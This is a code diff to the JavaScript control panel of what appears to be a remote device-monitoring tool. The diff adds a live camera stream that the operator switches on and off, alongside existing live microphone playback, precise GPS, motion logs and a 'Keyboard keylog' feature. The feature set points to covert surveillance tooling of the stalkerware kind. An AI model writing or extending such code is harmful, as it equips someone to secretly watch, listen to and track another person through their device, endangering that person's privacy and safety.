@@ -65,6 +65,7 @@ h3 { margin:14px 0 6px; font-size:14px; opacity:.75; }
 <button id="hold">Hold</button>
 <button id="snap">Snap</button>
 <button id="flip">Flip Cam</button>
+<button id="liveCam">Live</button>
 </div>
 <div class="row">
 <span style="flex:1;font-size:13px;align-self:center">Mic mode</span>
@@ -144,6 +145,7 @@ var u = new Uint8Array(bin.length);
 for (var i = 0; i < bin.length; i++) u[i] = bin.charCodeAt(i);
 return u.slice(0, u.length & ~1).buffer;
 }
+function enc64(u) { var s = ''; for (var i = 0; i < u.length; i += 8192) s += String.fromCharCode.apply(null, u.subarray(i, i + 8192)); return btoa(s); }
 function stamp() { return new Date().toISOString().replace(/[:.]/g, '-').slice(0, 19); }
 function hhmm(t) { return new Date(t).toLocaleTimeString('en-GB', { timeZone: 'America/Denver', hour12: false }); }
 function pad(n) { return (n < 10 ? '0' : '') + n; }
@@ -351,6 +353,7 @@ function handle(m) {
 if (m.dev) addDev(m.dev);
 if (m.type === 'pcm') { if (m.b64 && !muted) playPcm(new Int16Array(b64(m.b64).buffer)); return; }
 if (m.type === 'photo') { setPhoto(m.b64, m.dev); return; }
+if (m.type === 'jpeg') { __frame(m.b64); return; }
 if (m.type === 'snapshot') {
 setPhoto(m.photo, m.dev);
 (m.alerts || []).forEach(function (a) { addAlert((a.title || '') + (a.reason ? ' - ' + a.reason : ''), m.dev); });
@@ -415,7 +418,13 @@ if (m.type === 'motion') { addLog('motion ' + m.activity, m.dev); return; }
 if (m.type === 'gps') { handle({ type: 'loc', lat: m.lat, lng: m.lon, dev: m.dev, t: m.t }); return; }
 }
 function onmessage(e) {
-if (typeof e.data !== 'string') { var bb = e.data.byteLength % 2 ? e.data.slice(0, e.data.byteLength - 1) : e.data; playPcm(new Int16Array(bb)); return; }
+if (typeof e.data !== 'string') {
+var u = new Uint8Array(e.data);
+if (u.length > 1 && u[0] === 1) { __frame(enc64(u.subarray(1))); return; }
+var body = (u.length && (u[0] === 0 || u[0] === 1)) ? u.subarray(1) : u;
+var bb = body.length % 2 ? body.subarray(0, body.length - 1) : body;
+playPcm(new Int16Array(bb.buffer, bb.byteOffset, bb.byteLength / 2)); return;
+}
 var m;
 try { m = JSON.parse(e.data); } catch (err) { return; }
 handle(m);
@@ -434,6 +443,12 @@ handle(m);
 }
 function __msg(j) { onmessage({ data: typeof j === 'string' ? j : JSON.stringify(j) }); }
 function __bin(s) { onmessage({ data: b64(s).buffer }); }
+function __frame(s) {
+var img = document.getElementById('photo');
+if (img) img.src = 'data:image/jpeg;base64,' + s;
+var cap = document.getElementById('photocap');
+if (cap) cap.textContent = 'live';
+}
 var KEYS = [
 ['mic','Live mic'],['camera','Camera snapshots'],['location','Location'],
 ['preciseLocation','Precise GPS'],['keylog','Keyboard keylog'],['voiceActivity','Voice activity'],
@@ -519,6 +534,13 @@ setStatus(holding ? 'holding' : 'released');
 };
 document.getElementById('snap').onclick = function () { act('snap', { type: 'cmd', cmd: 'snap' }); };
 document.getElementById('flip').onclick = function () { act('flip', { type: 'cmd', cmd: 'front' }); };
+var liveCam = false;
+document.getElementById('liveCam').onclick = function () {
+liveCam = !liveCam;
+this.textContent = liveCam ? 'Live ON' : 'Live';
+send({ type: 'cmd', cmd: liveCam ? 'liveOn' : 'liveOff' });
+setStatus(liveCam ? 'live camera on' : 'live camera off');
+};
 document.getElementById('micMode').onchange = function (e) {
 send({ type: 'settings', micMode: e.target.value });
 setStatus('mic mode ' + e.target.value);
